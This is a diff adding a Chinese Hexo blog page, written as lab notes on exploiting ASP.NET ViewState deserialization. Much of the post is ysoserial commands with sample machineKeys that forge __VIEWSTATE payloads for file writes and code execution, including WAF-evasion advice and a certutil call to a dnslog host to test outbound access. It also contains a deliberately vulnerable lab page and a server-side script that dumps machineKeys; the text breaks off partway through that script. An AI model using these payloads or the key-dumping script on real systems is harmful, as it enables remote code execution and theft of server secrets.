@@ -1,0 +1,746 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+  
+<head>
+  <meta charset="utf-8">
+  <meta name="author" content="董沅鑫, yuanxin.me@gmail.com" />
+  
+  
+  
+  <title>Viewstate 反序列化漏洞验证及利用 | 隐形卟</title>
+
+  <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
+
+  
+    <meta name="keywords" content="Hexo, theme-bmw" />
+  
+
+  <script>
+    console.log('\n%c Hexo-theme-bmw v4.0 ' + '%c 🎉 https://github.com/dongyuanxin/theme-bmw 🎉\n' + '\n%c View demo online ' + '%c 🔍 https://godbmw.com/ 🔍  \n' , 'color: #fadfa3; background: #030307; padding:3px 0;', '', 'color: #fadfa3; background: #030307; padding:3px 0;', '');
+  </script>
+
+  
+    <meta name="description" content="日常随笔">
+  
+
+  
+
+  
+    <link rel="icon" href="/images/favicon.ico">
+    <link rel="apple-touch-icon" href="/images/touch-icon.png">
+  
+
+  <link href="https://cdn.bootcss.com/fancybox/3.5.2/jquery.fancybox.min.css" rel="stylesheet">
+  
+<link rel="stylesheet" href="/css/base.css">
+<link rel="stylesheet" href="/icon/iconfont.css">
+<link rel="stylesheet" href="/css/github-markdown.css">
+<link rel="stylesheet" href="/css/highlight.css">
+
+
+  
+<script src="/js/util.js"></script>
+<script src="/js/valine.min.js"></script>
+
+
+  
+
+  
+    <link href="https://cdn.bootcss.com/aplayer/1.10.1/APlayer.min.css" rel="stylesheet">
+    <script src="https://cdn.bootcss.com/aplayer/1.10.1/APlayer.min.js" async></script>
+  
+
+  
+    <link href="https://cdn.bootcss.com/social-share.js/1.0.16/css/share.min.css" rel="stylesheet">
+  
+  
+  <script src="//cdn.bootcss.com/jquery/3.3.1/jquery.min.js" async></script>
+  
+  
+
+<meta name="generator" content="Hexo 8.1.1"></head>
+
+  <body>
+
+    
+
+    <div id="app">
+
+      <div class="header-wrap">
+  <header>
+    <div class="site-brand">
+      <div class="site-title">
+        <a href="/">日常随笔，谁家正经人谁做笔记啊 ！！！</a>
+      </div>
+    </div>
+    <nav class="site-navigation">
+      <ul class="nav-menu">
+      
+        <li class="nav-item" data-path="/">
+          
+            <a 
+              href="/"
+              target="_self"
+            >
+              主页
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/archives/">
+          
+            <a 
+              href="/archives/"
+              target="_self"
+            >
+              归档
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/categories/">
+          
+            <a 
+              href="/categories/"
+              target="_self"
+            >
+              分类
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/tags/">
+          
+            <a 
+              href="/tags/"
+              target="_self"
+            >
+              标签
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/friends/">
+          
+            <a 
+              href="/friends/"
+              target="_self"
+            >
+              友链
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/about/">
+          
+            <a 
+              href="/about/"
+              target="_self"
+            >
+              关于
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="">
+          
+            <a href="javascript:void(0);" v-else>抓到我</a>
+            <ul class="nav-menu--dropdown">
+              
+                <li>
+                  <a 
+                    href="#" 
+                    target="_blank"
+                  >
+                    Github
+                  </a>
+                </li>
+              
+                <li>
+                  <a 
+                    href="#" 
+                    target="_blank"
+                  >
+                    知乎
+                  </a>
+                </li>
+              
+            </ul>
+          
+        </li>
+      
+      </ul>
+    </nav>
+    <i class="iconfont icon-menu"></i>
+  </header>
+</div>
+
+<script>
+  let links = document.querySelectorAll('.nav-item');
+  for(let link of links){
+    let childrenLink = link.querySelector('ul');
+    link.addEventListener('mouseenter', () => {
+      if(childrenLink) {
+        childrenLink.className = "nav-menu--dropdown active";
+      }
+    })
+    link.addEventListener('mouseleave', () => {
+      if(childrenLink) {
+        childrenLink.className = "nav-menu--dropdown";
+      }
+    })
+  }
+  let rootRealPath = getRealPath(window.location.pathname, true);
+  for(let link of links) {
+    let linkPath = link.getAttribute("data-path");
+    if(linkPath && getRealPath(linkPath, true) === rootRealPath) {
+      link.className = "nav-item hover";
+    }
+  }
+
+  let iconMenu = document.querySelector("i.iconfont.icon-menu"),
+    iconMenuClicked = false;
+  let navDOM = document.querySelector("nav.site-navigation");
+  iconMenu.addEventListener("click", () => {
+    iconMenuClicked 
+      ? navDOM.className = "site-navigation active"
+      : navDOM.className = "site-navigation";
+    iconMenuClicked = !iconMenuClicked;
+  })
+</script>
+
+      
+
+
+
+
+
+
+
+
+<div class="container post-index">
+
+  
+
+<div class="post">
+  <h1 class="article-title">
+    <span>Viewstate 反序列化漏洞验证及利用</span>
+  </h1>
+  <div class="article-top-meta">
+    <span>
+      发布 : 
+      2024-04-27
+    </span>
+    
+    
+      <span>
+        浏览 : <span class="article-timer" data-identity="Viewstate 反序列化"></span>
+      </span>
+    
+  </div>
+
+  
+
+  <div class="article-content">
+    <div class="markdown-body">
+      <p>viewstate 反序列化</p>
+<h3 id="漏洞复现"><a href="#漏洞复现" class="headerlink" title="漏洞复现"></a>漏洞复现</h3><h4 id="版本区别"><a href="#版本区别" class="headerlink" title="版本区别"></a>版本区别</h4><p>禁用 MAC 签名时, 直接打，启用 MAC 签名时, 分为两种情况</p>
+<p>validation ：校验加密方式</p>
+<p>validationKey： 校验加密密钥</p>
+<p>decryption：解密方式</p>
+<p>decryptionKey：解密密钥</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line">.NET Framework 4.5 (4.0) 版本之前 (legacy 模式, 可忽略加密)</span><br><span class="line"></span><br><span class="line">已知 validation 和 validationKey</span><br><span class="line">已知__VIEWSTATEGENERATOR或 apppath 和 path</span><br><span class="line">.NET Framework 4.5 版本之后 (必须加密)</span><br><span class="line"></span><br><span class="line">已知 validation 和 validationKey</span><br><span class="line">已知 decryption 和 decryptionKey</span><br><span class="line">已知 apppath 和 path (__VIEWSTATEGENERATOR不可用) ，也就是当知道__VIEWSTATEGENERATOR 时，可以不用指定--apppath 和 --path 参数。转而使用--generator 参数，（__VIEWSTATEGENERATOR 值在网页源码中寻找）</span><br><span class="line"></span><br><span class="line">当知道decryptionKey 时，还可以对 ViewState 的payload进行加密绕过WAF，加密参数--isencrypted</span><br><span class="line"></span><br></pre></td></tr></table></figure>
+
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br></pre></td><td class="code"><pre><span class="line"># .NET Framework &gt;= 4.5</span><br><span class="line"># 即 machineKey 的 compatibilityMode 为 Framework45</span><br><span class="line"># 同时指定 validationKey 和 decryptionKey</span><br><span class="line">ysoserial.exe -g TextFormattingRunProperties -c &quot;calc.exe&quot; -p ViewState --validationalg=&quot;HMACSHA256&quot; --validationkey=&quot;EF1407C05ADB865C42081A561B731E8A319CE2E9797C541CD5315C1A8EFC9438&quot; --decryptionalg=&quot;Auto&quot; --decryptionkey=&quot;FAA167F315456DC99D5EE78D3228874AFDFFF581A16F0CCE060170420E52F7EB&quot; --apppath=&quot;/&quot; --path=&quot;/FirstPage.aspx&quot;</span><br><span class="line"></span><br><span class="line"># .NET Framework &lt; 4.5 (4.0)</span><br><span class="line"># 即 machineKey 的 compatibilityMode 为 Framework20SP1/Framework20SP2</span><br><span class="line"># 仅需指定 validationKey</span><br><span class="line"></span><br><span class="line"># 指定 apppath 和 path 时需要加上 --islegacy 参数</span><br><span class="line">ysoserial.exe -g TextFormattingRunProperties -c &quot;calc.exe&quot; -p ViewState --validationalg=&quot;SHA1&quot; --validationkey=&quot;70DBADBFF4B7A13BE67DD0B11B177936F8F3C98BCE2E0A4F222F7A769804D451ACDB196572FFF76106F33DCEA1571D061336E68B12CF0AF62D56829D2A48F1B0&quot; --apppath=&quot;/&quot; --path=&quot;/FirstPage.aspx&quot; --islegacy</span><br><span class="line"></span><br><span class="line"># 指定 generator 时无需加上 --islegacy 参数</span><br><span class="line">ysoserial.exe -g TextFormattingRunProperties -c &quot;calc.exe&quot; -p ViewState --validationalg=&quot;SHA1&quot; --validationkey=&quot;70DBADBFF4B7A13BE67DD0B11B177936F8F3C98BCE2E0A4F222F7A769804D451ACDB196572FFF76106F33DCEA1571D061336E68B12CF0AF62D56829D2A48F1B0&quot; --generator &quot;156D3223&quot;</span><br></pre></td></tr></table></figure>
+
+<p> machineKey 格式如下</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">&lt;machineKey validationKey=&quot;[String]&quot;  decryptionKey=&quot;[String]&quot; validation=&quot;[SHA1 | MD5 | 3DES | AES | HMACSHA256 | HMACSHA384 | HMACSHA512 | alg:algorithm_name]&quot;  decryption=&quot;[Auto | DES | 3DES | AES | alg:algorithm_name]&quot; /&gt;</span><br></pre></td></tr></table></figure>
+
+
+
+<h4 id="版本-NET-Framework-4-5"><a href="#版本-NET-Framework-4-5" class="headerlink" title="版本&gt;&#x3D;  .NET Framework 4.5"></a>版本&gt;&#x3D;  .NET Framework 4.5</h4><p>复现配置</p>
+<p>web.config </p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">&lt;?xml version=&quot;1.0&quot; encoding=&quot;UTF-8&quot;?&gt;</span><br><span class="line">&lt;configuration&gt;</span><br><span class="line">&lt;system.web&gt;</span><br><span class="line">&lt;customErrors mode=&quot;Off&quot;/&gt;</span><br><span class="line">    &lt;machineKey validationKey=&quot;b07b0f97365416288cf0247cffdf135d25f6be87&quot; decryptionKey=&quot;6f5f8bd0152af0168417716c0ccb8320e93d0133e9d06a0bb91bf87ee9d69dc3&quot; decryption=&quot;Auto&quot; validation=&quot;SHA1&quot; /&gt;</span><br><span class="line">&lt;/system.web&gt;</span><br><span class="line">&lt;/configuration&gt;</span><br></pre></td></tr></table></figure>
+
+<p>login.aspx</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br><span class="line">66</span><br></pre></td><td class="code"><pre><span class="line">&lt;%@ Page Language=&quot;C#&quot; %&gt;</span><br><span class="line">&lt;script runat=&quot;server&quot;&gt;</span><br><span class="line">    protected void Button1_Click(object sender, EventArgs e) &#123;</span><br><span class="line">        if (FileUpload1.HasFile) &#123;</span><br><span class="line">            try &#123;</span><br><span class="line">                System.Web.HttpContext context = System.Web.HttpContext.Current;</span><br><span class="line">                String filename = FileUpload1.FileName;</span><br><span class="line">                String extension = System.IO.Path.GetExtension(filename).ToLower();</span><br><span class="line">                String[] blacklists = &#123;&quot;.aspx&quot;, &quot;.config&quot;, &quot;.ashx&quot;, &quot;.asmx&quot;, &quot;.aspq&quot;, &quot;.axd&quot;, &quot;.cshtm&quot;, &quot;.cshtml&quot;, &quot;.rem&quot;, &quot;.soap&quot;, &quot;.vbhtm&quot;, &quot;.vbhtml&quot;, &quot;.asa&quot;, &quot;.asp&quot;, &quot;.cer&quot;&#125;;</span><br><span class="line">                if (blacklists.Any(extension.Contains)) &#123;</span><br><span class="line">                    Label1.Text = &quot;What do you do?&quot;;</span><br><span class="line">                &#125; else &#123;</span><br><span class="line">                    String ip = context.Request.ServerVariables[&quot;REMOTE_ADDR&quot;];</span><br><span class="line">                    String upload_base = Server.MapPath(&quot;/&quot;) + &quot;test/&quot;;</span><br><span class="line">                    if (!System.IO.Directory.Exists(upload_base)) &#123;</span><br><span class="line">                        System.IO.Directory.CreateDirectory(upload_base);</span><br><span class="line">                    &#125;</span><br><span class="line"></span><br><span class="line">                    filename = Guid.NewGuid() + extension;</span><br><span class="line">                    FileUpload1.SaveAs(upload_base + filename);</span><br><span class="line"></span><br><span class="line">                    Label1.Text = String.Format(&quot;&lt;a href=&#x27;files/&#123;1&#125;&#x27;&gt;This is file&lt;/a&gt;&quot;, ip, filename);</span><br><span class="line">                &#125;</span><br><span class="line">            &#125;</span><br><span class="line">            catch (Exception ex)</span><br><span class="line">            &#123;</span><br><span class="line">                Label1.Text = &quot;ERROR: &quot; + ex.Message.ToString();</span><br><span class="line">            &#125;</span><br><span class="line">        &#125; else &#123;</span><br><span class="line">            Label1.Text = &quot;You have not specified a file.&quot;;</span><br><span class="line">        &#125;</span><br><span class="line">    &#125;</span><br><span class="line">&lt;/script&gt;</span><br><span class="line"></span><br><span class="line">&lt;!DOCTYPE html&gt;</span><br><span class="line">&lt;html&gt;</span><br><span class="line">&lt;head runat=&quot;server&quot;&gt;</span><br><span class="line">    &lt;meta http-equiv=&quot;Content-Type&quot; content=&quot;text/html; charset=utf-8&quot; /&gt;</span><br><span class="line">    &lt;link rel=&quot;stylesheet&quot; type=&quot;text/css&quot; href=&quot;bootstrap.min.css&quot;&gt;</span><br><span class="line">    &lt;title&gt;Why so Serials?&lt;/title&gt;</span><br><span class="line">&lt;/head&gt;</span><br><span class="line">&lt;body&gt;</span><br><span class="line">  &lt;div class=&quot;container&quot;&gt;</span><br><span class="line">    &lt;div class=&quot;jumbotron&quot; style=&#x27;background: #f7f7f7&#x27;&gt;</span><br><span class="line">        &lt;h1&gt;Why so Serials?&lt;/h1&gt;</span><br><span class="line">        &lt;p&gt;May the &lt;b&gt;&lt;a href=&#x27;Default.aspx.txt&#x27;&gt;source&lt;/a&gt;&lt;/b&gt; be with you!&lt;/p&gt;</span><br><span class="line">        &lt;br /&gt;</span><br><span class="line">        &lt;form id=&quot;form1&quot; runat=&quot;server&quot;&gt;</span><br><span class="line">            &lt;div class=&quot;input-group&quot;&gt;</span><br><span class="line">                &lt;asp:FileUpload ID=&quot;FileUpload1&quot; runat=&quot;server&quot; class=&quot;form-control&quot;/&gt;</span><br><span class="line">                &lt;span class=&quot;input-group-btn&quot;&gt;</span><br><span class="line">                    &lt;asp:Button ID=&quot;Button1&quot; runat=&quot;server&quot; OnClick=&quot;Button1_Click&quot; </span><br><span class="line">                 Text=&quot;GO&quot; class=&quot;btn&quot;/&gt;</span><br><span class="line">                &lt;/span&gt;</span><br><span class="line">            &lt;/div&gt;</span><br><span class="line">            &lt;br /&gt;</span><br><span class="line">            &lt;br /&gt;</span><br><span class="line">            &lt;br /&gt;</span><br><span class="line">            &lt;div class=&quot;alert alert-primary text-center&quot;&gt;</span><br><span class="line">                &lt;asp:Label ID=&quot;Label1&quot; runat=&quot;server&quot;&gt;&lt;/asp:Label&gt;</span><br><span class="line">            &lt;/div&gt;</span><br><span class="line">        &lt;/form&gt;</span><br><span class="line">    &lt;/div&gt;</span><br><span class="line">  &lt;/div&gt;</span><br><span class="line">&lt;/body&gt;</span><br><span class="line">&lt;/html&gt;</span><br></pre></td></tr></table></figure>
+
+
+
+<p>payload</p>
+<p>需要同时指定 validationKey 和 decryptionKey ，指定 –path和apppath的时候需要加上–islegacy 参数，可以加–isdebug 增加生成信息</p>
+<p>写文件</p>
+<p>序列化后的数据放到参数__VIEWSTATE&#x3D; 中，path 参数为要提交的url相对路径，可以对任意一个aspx页面(实战中有的.aspx文件会执行失败，需要更换找到可以正常执行的aspx页面，判断是aspx 与.aspx.cs 分离的原因)进行提交payload</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">ysoserial.exe -g TextFormattingRunProperties -c &quot;echo 123 &gt; c:\windows\temp\test.txt&quot; -p ViewState --validationalg=&quot;SHA1&quot; --validationkey=&quot;b07b0f97365416288cf0247cffdf135d25f6be87&quot; --apppath=&quot;/&quot; --path=&quot;/login.aspx&quot; --islegacy</span><br></pre></td></tr></table></figure>
+
+<p>探测出网</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">ysoserial.exe -p ViewState -g TextFormattingRunProperties  -c &quot;certutil -urlcache -split -f http://afafc4e5.log.dnslog.biz/1&quot; --path=&quot;/login.aspx&quot; --apppath=&quot;/&quot; --decryptionalg=&quot;AES&quot; --decryptionkey=&quot;6f5f8bd0152af0168417716c0ccb8320e93d0133e9d06a0bb91bf87ee9d69dc3&quot; --validationalg=&quot;SHA1&quot; --validationkey=&quot;b07b0f97365416288cf0247cffdf135d25f6be87&quot; --islegacy</span><br></pre></td></tr></table></figure>
+
+<p>不出网回显</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">注意事项：如在--path=&quot;Default.aspx&quot; 页面执行开启的ignore 执行回显，则只能在--path=&quot;Default.aspx&quot;页面执行cmd命令回显，其他页面不行。且不一定能够百分百执行结果能够回显出来</span><br></pre></td></tr></table></figure>
+
+<p>打ActivitySurrogateDisableTypeCheck利用链，使用代码ExploitClass.cs代码执行回显</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">ysoserial.exe -p ViewState -g ActivitySurrogateDisableTypeCheck -c &quot;ignore&quot; --path=&quot;/Default.aspx&quot; --apppath=&quot;/&quot; --decryptionalg=&quot;DES&quot; --decryptionkey=&quot;6f5f8bd0152af0168417716c0ccb8320e93d0133e9d06a0bb91bf87ee9d69dc3&quot; --validationalg=&quot;MD5&quot; --validationkey=&quot;b07b0f97365416288cf0247cffdf135d25f6be87&quot; --islegacy</span><br><span class="line"></span><br></pre></td></tr></table></figure>
+
+<p>需要带上cmd参数进行命令执行</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">ysoserial.exe -p ViewState -g ActivitySurrogateSelectorFromFile -c &quot;exp.cs;./System.dll;./System.Web.dll&quot; --path=&quot;/Default.aspx&quot; --apppath=&quot;/&quot; --validationalg=&quot;MD5&quot; --validationkey=&quot;b07b0f97365416288cf0247cffdf135d25f6be87&quot; --decryptionalg=&quot;DES&quot; --islegacy</span><br><span class="line"></span><br></pre></td></tr></table></figure>
+
+<h4 id="版本"><a href="#版本" class="headerlink" title="版本&lt;&#x3D; .NET Framework 4.0"></a>版本&lt;&#x3D; .NET Framework 4.0</h4><p>需要指定validationKey ，指定 –path和apppath的时候需要加上–islegacy 参数，可以加–isdebug 增加生成信息</p>
+<p>写文件，如果参数没有–path 会出现校验失败。–decryptionalg ，–apppath参数可以忽略</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">ysoserial.exe -g TextFormattingRunProperties -c &quot;echo 123 &gt; c:\users\public\1.txt&quot; -p ViewState --validationalg=&quot;SHA1&quot; --validationkey=&quot;990158A5BC10303EE18D384CECB4C6B1BD0DFDAD13EDCCE9BB5486A8C0709796D9235E286ECBED3611A892A3C4BD88A2C039C1F2DF0B466A0D530A86D384CB80&quot; --decryptionalg=&quot;AES&quot; --decryptionkey=&quot;390E047A49D6A219A77E11626FF2503DD4544E3C5915421A&quot; --apppath=&quot;/&quot; --path=&quot;/login.aspx&quot; --islegacy</span><br></pre></td></tr></table></figure>
+
+<p>写入成功</p>
+<p><img src="/images/%E6%BC%8F%E6%B4%9E/assets/image-20240807173833390.png"></p>
+<p>参数不全或者不对会写入失败，提示validationkey 不一致</p>
+<p><img src="/images/%E6%BC%8F%E6%B4%9E/assets/image-20240807173954840.png"></p>
+<p>不出网回显</p>
+<p>打ActivitySurrogateDisableTypeCheck利用链，使用代码ExploitClass.cs代码执行回显</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">ysoserial.exe -p ViewState -g ActivitySurrogateDisableTypeCheck -c &quot;ignore&quot; --path=&quot;/login.aspx&quot; --apppath=&quot;/&quot; --decryptionalg=&quot;AES&quot; --decryptionkey=&quot;390E047A49D6A219A77E11626FF2503DD4544E3C5915421A&quot; --validationalg=&quot;SHA1&quot; --validationkey=&quot;990158A5BC10303EE18D384CECB4C6B1BD0DFDAD13EDCCE9BB5486A8C0709796D9235E286ECBED3611A892A3C4BD88A2C039C1F2DF0B466A0D530A86D384CB80&quot;  --islegacy</span><br></pre></td></tr></table></figure>
+
+
+
+<p>执行命令</p>
+<p>需要带上cmd参数进行命令执行。</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">ysoserial.exe -p ViewState -g ActivitySurrogateSelectorFromFile -c &quot;exp.cs;./System.dll;./System.Web.dll&quot; --path=&quot;/login.aspx&quot; --apppath=&quot;/&quot; --decryptionalg=&quot;AES&quot; --decryptionkey=&quot;390E047A49D6A219A77E11626FF2503DD4544E3C5915421A&quot; --validationalg=&quot;SHA1&quot; --validationkey=&quot;990158A5BC10303EE18D384CECB4C6B1BD0DFDAD13EDCCE9BB5486A8C0709796D9235E286ECBED3611A892A3C4BD88A2C039C1F2DF0B466A0D530A86D384CB80&quot; --islegacy</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/%E6%BC%8F%E6%B4%9E/assets/image-20240807233645456.png"></p>
+<h4 id="asp-net自动生成machineKey时"><a href="#asp-net自动生成machineKey时" class="headerlink" title="asp.net自动生成machineKey时"></a>asp.net自动生成machineKey时</h4><p>如脚本获取到的machineKey</p>
+<p><img src="/images/%E6%BC%8F%E6%B4%9E/assets/image-20240817155022844.png"></p>
+<p>当asp.net自动生成machineKey时，不能直接使用，需要找到对应的AutoGenerate,IsolateApps 的密钥key进行反序列化</p>
+<h3 id="问题"><a href="#问题" class="headerlink" title="问题"></a>问题</h3><p>当validationkey，decryptionkey不是十六进制字符串时，会无法生成payload</p>
+<p><img src="/images/%E6%BC%8F%E6%B4%9E/assets/image-20240808155754802.png"></p>
+<p>参考链接：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">https://soroush.me/blog/2019/04/exploiting-deserialisation-in-asp-net-via-viewstate/</span><br><span class="line">https://book.hacktricks.xyz/pentesting-web/deserialization/exploiting-__viewstate-parameter</span><br><span class="line">https://exp10it.io/2024/02/asp.net-viewstate-%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96/#%E4%BC%AA%E9%80%A0</span><br></pre></td></tr></table></figure>
+
+<p>获取ViewState machineKey 脚本</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br><span class="line">66</span><br><span class="line">67</span><br><span class="line">68</span><br><span class="line">69</span><br><span class="line">70</span><br><span class="line">71</span><br><span class="line">72</span><br><span class="line">73</span><br><span class="line">74</span><br><span class="line">75</span><br><span class="line">76</span><br><span class="line">77</span><br><span class="line">78</span><br><span class="line">79</span><br><span class="line">80</span><br><span class="line">81</span><br><span class="line">82</span><br><span class="line">83</span><br><span class="line">84</span><br><span class="line">85</span><br><span class="line">86</span><br><span class="line">87</span><br><span class="line">88</span><br><span class="line">89</span><br><span class="line">90</span><br><span class="line">91</span><br><span class="line">92</span><br><span class="line">93</span><br><span class="line">94</span><br><span class="line">95</span><br><span class="line">96</span><br><span class="line">97</span><br><span class="line">98</span><br><span class="line">99</span><br><span class="line">100</span><br><span class="line">101</span><br><span class="line">102</span><br><span class="line">103</span><br><span class="line">104</span><br><span class="line">105</span><br><span class="line">106</span><br><span class="line">107</span><br><span class="line">108</span><br></pre></td><td class="code"><pre><span class="line">&lt;%@ Import Namespace=&quot;System.Diagnostics&quot; %&gt;</span><br><span class="line">&lt;%@ Import Namespace=&quot;System.IO&quot; %&gt;</span><br><span class="line">&lt;script runat=&quot;server&quot; language=&quot;C#&quot; CODEPAGE=&quot;65001&quot;&gt;</span><br><span class="line">public void GetAutoMachineKeys()</span><br><span class="line">&#123;</span><br><span class="line">    var netVersion = Microsoft.Win32.Registry.GetValue(&quot;HKEY_LOCAL_MACHINE\\SOFTWARE\\Microsoft\\NETFramework Setup\\NDP\\v4\\Full\\&quot;, &quot;Version&quot;, Microsoft.Win32.RegistryValueKind.ExpandString);</span><br><span class="line">    if (netVersion != null)</span><br><span class="line">        Response.Write(&quot;&lt;b&gt;NetVersion: &lt;/b&gt;&quot; + netVersion);</span><br><span class="line">    Response.Write(&quot;&lt;br/&gt;&lt;hr/&gt;&quot;);</span><br><span class="line">    //==========================================================================</span><br><span class="line">    var systemWebAsm = System.Reflection.Assembly.Load(&quot;System.Web, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b03f5f7f11d50a3a&quot;);</span><br><span class="line">    var machineKeySectionType = systemWebAsm.GetType(&quot;System.Web.Configuration.MachineKeySection&quot;);</span><br><span class="line">    var getApplicationConfigMethod = machineKeySectionType.GetMethod(&quot;GetApplicationConfig&quot;, System.Reflection.BindingFlags.Static | System.Reflection.BindingFlags.NonPublic);</span><br><span class="line">    var config = (System.Web.Configuration.MachineKeySection)getApplicationConfigMethod.Invoke(null, new object[0]);</span><br><span class="line">    Response.Write(&quot;&lt;b&gt;ValidationKey:&lt;/b&gt; &quot; + config.ValidationKey);</span><br><span class="line">    Response.Write(&quot;&lt;br/&gt;&quot;);</span><br><span class="line">    Response.Write(&quot;&lt;b&gt;ValidationAlg:&lt;/b&gt; &quot; + config.Validation);</span><br><span class="line">    Response.Write(&quot;&lt;br/&gt;&quot;);</span><br><span class="line">    Response.Write(&quot;&lt;b&gt;DecryptionKey:&lt;/b&gt; &quot; + config.DecryptionKey);</span><br><span class="line">    Response.Write(&quot;&lt;br/&gt;&quot;);</span><br><span class="line">    Response.Write(&quot;&lt;b&gt;DecryptionAlg:&lt;/b&gt; &quot; + config.Decryption);</span><br><span class="line">    Response.Write(&quot;&lt;br/&gt;&quot;);</span><br><span class="line">    Response.Write(&quot;&lt;b&gt;CompatibilityMode:&lt;/b&gt; &quot; + config.CompatibilityMode);</span><br><span class="line">    Response.Write(&quot;&lt;br/&gt;&lt;hr/&gt;&quot;);</span><br><span class="line">    //==========================================================================</span><br><span class="line">    var typeMachineKeyMasterKeyProvider = systemWebAsm.GetType(&quot;System.Web.Security.Cryptography.MachineKeyMasterKeyProvider&quot;);</span><br><span class="line">    var instance = typeMachineKeyMasterKeyProvider.Assembly.CreateInstance(typeMachineKeyMasterKeyProvider.FullName, false, System.Reflection.BindingFlags.Instance | System.Reflection.BindingFlags.NonPublic, null, new object[] &#123; config, null, null, null, null &#125;, null, null);</span><br><span class="line">    var validationKey = 